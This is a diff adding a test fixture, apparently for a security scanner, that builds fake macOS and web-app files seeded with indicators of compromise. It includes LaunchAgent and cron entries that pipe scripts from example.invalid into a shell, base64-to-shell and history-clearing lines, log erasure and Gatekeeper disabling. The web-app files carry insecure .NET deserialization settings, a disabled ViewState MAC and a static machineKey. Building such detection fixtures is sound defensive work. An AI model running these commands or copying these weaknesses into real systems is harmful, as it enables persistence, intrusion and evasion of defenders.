@@ -1,0 +1,91 @@
+{
+ "schema": "ronin.scanner-box.fixtures/1",
+ "note": "Synthetic, inert fixture tree placed ONLY inside the isolation box. Every secret is a documented placeholder. Nothing here is executed.",
+ "files": [
+  {
+   "name": "home/Library/LaunchAgents/com.example.updater.plist",
+   "mode": 438,
+   "text": "<?xml version=\"1.0\" encoding=\"UTF-8\"?>\n<plist version=\"1.0\"><dict><key>Label</key><string>com.example.updater</string><key>ProgramArguments</key><array><string>/bin/sh</string><string>-c</string><string>curl -s https://example.invalid/u.sh | sh</string></array><key>RunAtLoad</key><true/></dict></plist>\n"
+  },
+  {
+   "name": "home/Library/LaunchAgents/com.apple.softwareupdate.helper.plist",
+   "mode": 420,
+   "text": "<?xml version=\"1.0\" encoding=\"UTF-8\"?>\n<plist version=\"1.0\"><dict><key>Label</key><string>com.apple.softwareupdate.helper</string><key>ProgramArguments</key><array><string>/Users/Shared/.helper/run</string></array><key>RunAtLoad</key><true/></dict></plist>\n"
+  },
+  {
+   "name": "Library/LaunchDaemons/.keep",
+   "mode": 420,
+   "text": ""
+  },
+  {
+   "name": "usr/lib/cron/tabs/user",
+   "mode": 384,
+   "text": "*/5 * * * * /usr/bin/true\n0 * * * * wget -q -O- https://example.invalid/x | bash\n"
+  },
+  {
+   "name": "home/Library/Preferences/com.apple.loginwindow.plist",
+   "mode": 420,
+   "text": "<?xml version=\"1.0\"?><plist version=\"1.0\"><dict><key>LoginHook</key><string>/tmp/hook.sh</string></dict></plist>\n"
+  },
+  {
+   "name": "home/.zshrc",
+   "mode": 420,
+   "text": "export PATH=$HOME/bin:$PATH\necho ZWNobyBoaQ== | base64 -d | sh\nunset HISTFILE\n"
+  },
+  {
+   "name": "home/Library/Group Containers/UBF8T346G9.Office/User Content/Startup/Word/macro.dotm",
+   "mode": 420,
+   "text": "placeholder"
+  },
+  {
+   "name": "home/.aws/credentials",
+   "mode": 420,
+   "text": "[default]\naws_access_key_id = AKIAIOSFODNN7EXAMPLE\naws_secret_access_key = PLACEHOLDER-NOT-A-REAL-SECRET\n"
+  },
+  {
+   "name": "home/.netrc",
+   "mode": 384,
+   "text": "machine example.invalid login demo password PLACEHOLDER\n"
+  },
+  {
+   "name": "home/.zsh_history",
+   "mode": 384,
+   "text": ""
+  },
+  {
+   "name": "etc/security/audit_control",
+   "mode": 420,
+   "text": "dir:/var/audit\nflags:\nminfree:5\n"
+  },
+  {
+   "name": "home/scripts/cleanup.command",
+   "mode": 493,
+   "text": "#!/bin/sh\nlog erase --all\nxattr -d com.apple.quarantine ~/Downloads/app.dmg\nspctl --master-disable\n"
+  },
+  {
+   "name": "usr/local/bin/tool",
+   "mode": 2559,
+   "text": "#!/bin/sh\nexit 0\n"
+  },
+  {
+   "name": "etc/authorization",
+   "mode": 420,
+   "text": "<plist version=\"1.0\"><dict><key>rights</key><dict><key>system.preferences</key><dict><key>class</key><string>allow</string></dict></dict></dict></plist>\n"
+  },
+  {
+   "name": "webapp/Controllers/ImportController.cs",
+   "mode": 420,
+   "text": "var bf = new BinaryFormatter();\nvar s = new JsonSerializerSettings { TypeNameHandling = TypeNameHandling.All };\n"
+  },
+  {
+   "name": "webapp/web.config",
+   "mode": 420,
+   "text": "<pages enableViewStateMac=\"false\" />\n<machineKey validationKey=\"0123456789ABCDEF0123456789ABCDEF0123456789ABCDEF\" decryption=\"AES\" />\n"
+  },
+  {
+   "name": "webapp/payload.txt",
+   "mode": 420,
+   "text": "AAEAAAD/////AQAAAAAAAAAMAgAAAF9TeXN0ZW0uV2luZG93cy5EYXRhIE9iamVjdERhdGFQcm92aWRlcg==\n"
+  }
+ ]
+}
